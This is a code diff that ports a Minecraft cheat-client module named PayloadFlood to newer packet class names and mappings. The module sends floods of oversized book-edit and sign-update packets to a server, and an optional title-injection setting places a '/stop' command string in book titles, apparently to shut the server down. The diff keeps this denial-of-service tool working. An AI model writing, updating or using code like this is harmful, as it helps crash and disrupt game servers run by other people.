@@ -11,10 +11,9 @@ import meteordevelopment.meteorclient.settings.Setting;
 import meteordevelopment.meteorclient.settings.SettingGroup;
 import meteordevelopment.meteorclient.systems.modules.Module;
 import meteordevelopment.orbit.EventHandler;
-import net.minecraft.network.packet.c2s.play.BookUpdateC2SPacket;
-import net.minecraft.network.packet.c2s.play.UpdateSignC2SPacket;
-import net.minecraft.util.math.BlockPos;
-
+import net.minecraft.core.BlockPos;
+import net.minecraft.network.protocol.game.ServerboundEditBookPacket;
+import net.minecraft.network.protocol.game.ServerboundSignUpdatePacket;
 import java.util.ArrayList;
 import java.util.List;
 import java.util.Optional;
@@ -121,15 +120,15 @@ public class PayloadFlood extends Module {
         List<String> pages = new ArrayList<>();
         for (int i = 0; i < pagesPerPacket.get(); i++) pages.add(page);
         Optional<String> title = titleInjection.get() ? Optional.of("/stop" + Math.random() * 400) : Optional.empty();
-        mc.player.networkHandler.sendPacket(new BookUpdateC2SPacket(
+        mc.player.connection.send(new ServerboundEditBookPacket(
             mc.player.getInventory().getSelectedSlot(), pages, title));
             packetsSent++;
     }
 
     private void sendSign() {
         String line = text(lineSize.get());
-        mc.player.networkHandler.sendPacket(new UpdateSignC2SPacket(
-            BlockPos.ORIGIN, true, line, line, line, line));
+        mc.player.connection.send(new ServerboundSignUpdatePacket(
+            BlockPos.ZERO, true, line, line, line, line));
             packetsSent++;
     }
 
